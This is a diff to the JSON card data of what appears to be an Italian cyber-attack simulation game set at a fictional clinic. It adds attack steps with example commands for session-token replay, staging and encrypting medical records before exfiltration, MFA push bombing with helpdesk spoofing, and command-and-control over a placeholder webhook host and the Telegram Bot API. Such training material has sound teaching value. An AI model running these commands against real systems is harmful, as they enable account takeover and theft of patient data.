@@ -686,7 +686,8 @@
     ],
     "unlocks": [
       "K5-02",
-      "K5-05"
+      "K5-05",
+      "K5-08"
     ],
     "requires_clues": [],
     "requires_vuln": null,
@@ -710,7 +711,8 @@
     "unlocks": [
       "K5-02",
       "K5-03",
-      "K5-04"
+      "K5-04",
+      "K5-06"
     ],
     "requires_clues": [],
     "requires_vuln": [
@@ -733,7 +735,8 @@
       "WEB"
     ],
     "unlocks": [
-      "K5-01"
+      "K5-01",
+      "K5-06"
     ],
     "requires_clues": [],
     "requires_vuln": [
@@ -758,7 +761,8 @@
     ],
     "unlocks": [
       "K5-01",
-      "K7-01"
+      "K7-01",
+      "K5-07"
     ],
     "requires_clues": [],
     "requires_vuln": [
@@ -782,7 +786,8 @@
     ],
     "unlocks": [
       "K5-03",
-      "K5-04"
+      "K5-04",
+      "K5-06"
     ],
     "requires_clues": [
       "I-CRED"
@@ -806,7 +811,8 @@
     ],
     "unlocks": [
       "K5-04",
-      "K6-03"
+      "K6-03",
+      "K5-08"
     ],
     "requires_clues": [],
     "requires_vuln": [
@@ -855,7 +861,8 @@
     ],
     "unlocks": [
       "K5-04",
-      "K5-05"
+      "K5-05",
+      "K5-07"
     ],
     "requires_clues": [
       "I-FORN"
@@ -882,7 +889,8 @@
     ],
     "unlocks": [
       "K5-02",
-      "K7-01"
+      "K7-01",
+      "K5-07"
     ],
     "requires_clues": [],
     "requires_vuln": [
@@ -905,7 +913,8 @@
       "END"
     ],
     "unlocks": [
-      "K5-02"
+      "K5-02",
+      "K5-08"
     ],
     "requires_clues": [],
     "requires_vuln": [
@@ -931,7 +940,8 @@
     ],
     "unlocks": [
       "K6-01",
-      "K7-01"
+      "K7-01",
+      "K6-04"
     ],
     "requires_clues": [],
     "requires_vuln": null,
@@ -953,7 +963,8 @@
     ],
     "unlocks": [
       "K6-01",
-      "K6-02"
+      "K6-02",
+      "K6-05"
     ],
     "requires_clues": [],
     "requires_vuln": null,
@@ -1023,7 +1034,8 @@
     ],
     "unlocks": [
       "K5-03",
-      "K6-02"
+      "K6-02",
+      "K6-05"
     ],
     "requires_clues": [],
     "requires_vuln": null,
@@ -1031,6 +1043,88 @@
     "peek": null,
     "active": false,
     "effect_code": null
+  },
+  {
+    "id": "K5-06",
+    "phase": 5,
+    "name": "Abuso di token OAuth / Session Hijacking",
+    "tool": "Cookie-Editor / oauth-replay",
+    "command": "curl -s -b 'PHPSESSID=hijacked_tok' -H 'Authorization: Bearer eyJhbG...' https://portal.santavenera.lab/api/me",
+    "description": "Riusa cookie di sessione o token OAuth rubati per mantenere l'accesso applicativo senza reinserire le credenziali.",
+    "effect": "Riusa cookie di sessione o token OAuth rubati per mantenere l'accesso applicativo senza reinserire le credenziali.",
+    "cost": 2,
+    "score": 3,
+    "traces": [
+      "AUTH",
+      "WEB"
+    ],
+    "unlocks": [
+      "K6-04",
+      "K7-01"
+    ],
+    "requires_clues": [],
+    "requires_vuln": null,
+    "gains": [],
+    "peek": null,
+    "active": false,
+    "effect_code": null,
+    "webtool": false,
+    "xforce": false
+  },
+  {
+    "id": "K5-07",
+    "phase": 5,
+    "name": "Staging e Shadow Copy locale",
+    "tool": "vssadmin / 7z",
+    "command": "tar -czf /tmp/.sv_stage.tar.gz /var/ehr/referti && openssl enc -aes-256-cbc -in /tmp/.sv_stage.tar.gz -out /tmp/.cache.bin",
+    "description": "Raccoglie, cifra e accumula i referti e gli archivi in una directory temporanea prima dell'esfiltrazione.",
+    "effect": "Raccoglie, cifra e accumula i referti e gli archivi in una directory temporanea prima dell'esfiltrazione.",
+    "cost": 3,
+    "score": 4,
+    "traces": [
+      "DATI",
+      "END"
+    ],
+    "unlocks": [
+      "K6-04",
+      "K7-02",
+      "K7-03"
+    ],
+    "requires_clues": [],
+    "requires_vuln": null,
+    "gains": [],
+    "peek": null,
+    "active": false,
+    "effect_code": null,
+    "webtool": false,
+    "xforce": false
+  },
+  {
+    "id": "K5-08",
+    "phase": 5,
+    "name": "MFA Fatigue & Impersonificazione interna",
+    "tool": "MFA Push Bombing",
+    "command": "mfa-bomb --target m.rossi@santavenera.lab --count 25 --spoof-it-helpdesk",
+    "description": "Invia ripetute richieste push MFA o richieste interne fraudolente per ottenere approvazione dal personale sanitario.",
+    "effect": "Invia ripetute richieste push MFA o richieste interne fraudolente per ottenere approvazione dal personale sanitario.",
+    "cost": 3,
+    "score": 3,
+    "traces": [
+      "SOCIAL",
+      "AUTH"
+    ],
+    "unlocks": [
+      "K6-05",
+      "K7-04"
+    ],
+    "requires_clues": [],
+    "requires_vuln": null,
+    "gains": [],
+    "peek": null,
+    "active": false,
+    "effect_code": null,
+    "webtool": false,
+    "xforce": false
   },
   {
     "id": "K6-01",
@@ -1097,6 +1191,61 @@
     "active": false,
     "effect_code": null,
     "effect": "Controlla le telecamere della clinica per preparare un DDoS."
+  },
+  {
+    "id": "K6-04",
+    "phase": 6,
+    "name": "Canale C2 su Cloud / Webhook API",
+    "tool": "Cloud-C2 / Webhook",
+    "command": "curl -s -X POST https://hooks.cloud-relay.example/v1/sync -H 'Content-Type: application/json' -d '{\"node\":\"ehr-01\",\"cmd\":\"poll\"}'",
+    "description": "Maschera il traffico di comando e controllo dentro chiamate HTTPS verso servizi cloud e webhook legittimi.",
+    "effect": "Maschera il traffico di comando e controllo dentro chiamate HTTPS verso servizi cloud e webhook legittimi.",
+    "cost": 3,
+    "score": 4,
+    "traces": [
+      "WEB",
+      "DATI"
+    ],
+    "unlocks": [
+      "K7-01",
+      "K7-02",
+      "K7-03"
+    ],
+    "requires_clues": [],
+    "requires_vuln": null,
+    "gains": [],
+    "peek": null,
+    "active": false,
+    "effect_code": null,
+    "webtool": false,
+    "xforce": false
+  },
+  {
+    "id": "K6-05",
+    "phase": 6,
+    "name": "C2 via Bot di Messaggistica (Telegram / API)",
+    "tool": "Telegram Bot C2",
+    "command": "curl -s 'https://api.telegram.org/bot<TOKEN>/getUpdates?offset=-1' | jq -r '.result[].message.text'",
+    "description": "Usa bot e API di messaggistica cifrata per impartire comandi ed esfiltrare piccoli payload senza aprire porte in ingresso.",
+    "effect": "Usa bot e API di messaggistica cifrata per impartire comandi ed esfiltrare piccoli payload senza aprire porte in ingresso.",
+    "cost": 3,
+    "score": 3,
+    "traces": [
+      "DATI",
+      "END"
+    ],
+    "unlocks": [
+      "K7-04",
+      "K7-05"
+    ],
+    "requires_clues": [],
+    "requires_vuln": null,
+    "gains": [],
+    "peek": null,
+    "active": false,
+    "effect_code": null,
+    "webtool": false,
+    "xforce": false
   },
   {
     "id": "K7-01",
